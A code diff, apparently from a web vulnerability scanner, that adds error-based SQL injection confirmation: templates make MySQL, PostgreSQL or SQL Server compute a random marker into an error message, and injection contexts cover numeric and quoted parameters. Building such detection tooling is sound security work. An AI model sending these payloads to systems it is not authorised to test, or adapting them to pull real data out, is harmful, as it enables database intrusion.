@@ -3,6 +3,8 @@ package sqli
 
 import (
 	"context"
+	"fmt"
+	"math/rand/v2"
 	"regexp"
 	"slices"
 	"strconv"
@@ -149,6 +151,10 @@ func (t *tester) errorBased(ctx context.Context, base *httpx.Exchange) *finding.
 		conf := finding.ConfidenceFirm
 		if ok, _ := t.balancedIsClean(ctx, payload, h.dbms); ok {
 			conf = finding.ConfidenceCertain
+		} else if f := t.extract(ctx, h); f != nil {
+			// The balanced input errs too (a number: 1'' is no number),
+			// but the database computed a text of ours into its error.
+			return f
 		} else if identifierError.Match(ex.Body) && t.plainErrs(ctx, h.dbms) {
 			// An unknown column, which letters alone are too: the value is
 			// a column name (ORDER BY name' and namexyz, both unknown),
@@ -157,6 +163,52 @@ func (t *tester) errorBased(ctx context.Context, base *httpx.Exchange) *finding.
 			return nil
 		}
 		return t.finding("error-based", payload, conf, ex, map[string]string{"dbms": h.dbms, "error": h.text})
+	}
+	return nil
+}
+
+// extractExprs are, per database, an expression whose error message holds
+// a text the database computed: %[1]s and %[2]s are halves of a marker, and
+// %[3]d*%[4]d a product, so the request never holds the text itself.
+var extractExprs = map[string]string{
+	"MySQL":                `updatexml(1,concat(0x7e,'%[1]s','%[2]s',(%[3]d*%[4]d)),1)`,
+	"MariaDB":              `updatexml(1,concat(0x7e,'%[1]s','%[2]s',(%[3]d*%[4]d)),1)`,
+	"PostgreSQL":           `CAST('%[1]s'||'%[2]s'||(%[3]d*%[4]d) AS int)=1`,
+	"Microsoft SQL Server": `CONVERT(int,'%[1]s'+'%[2]s'+CAST(%[3]d*%[4]d AS varchar(20)))=1`,
+}
+
+// extractContexts put an expression after the value with AND, in a number,
+// a single-quoted string and a double-quoted one: AND only, and nothing
+// that ends the statement, as every payload here (see Check).
+var extractContexts = []string{" AND %s", "' AND %s AND '1'='1", `" AND %s AND "1"="1`}
+
+// extract confirms an error-based hit whose balanced input errs too: it
+// has the database compute a marker and a product into its own error
+// message (MySQL's XPATH error, a failed cast's value), shown in the
+// answer. Only where the database names the value in such errors.
+func (t *tester) extract(ctx context.Context, h *hit) *finding.Finding {
+	tmpl, ok := extractExprs[h.dbms]
+	if !ok {
+		return nil
+	}
+	for _, c := range extractContexts {
+		if err := ctx.Err(); err != nil {
+			return nil
+		}
+		head, tail := "yw"+strings.ToLower(inject.Letters(4)), strings.ToLower(inject.Letters(4))
+		a, b := 100+rand.Int64N(900), 100+rand.Int64N(900) //nolint:gosec // a marker, not a secret
+		payload := fmt.Sprintf(c, fmt.Sprintf(tmpl, head, tail, a, b))
+		ex, err := t.send(ctx, payload)
+		if err != nil {
+			continue
+		}
+		want := head + tail + strconv.FormatInt(a*b, 10)
+		if !strings.Contains(normalize(ex.Body), want) {
+			continue
+		}
+		f := t.finding("error-based", payload, finding.ConfidenceCertain, ex, map[string]string{"dbms": h.dbms,
+			"error": want, "extracted": "the database computed " + want + " into its error message"})
+		return f
 	}
 	return nil
 }
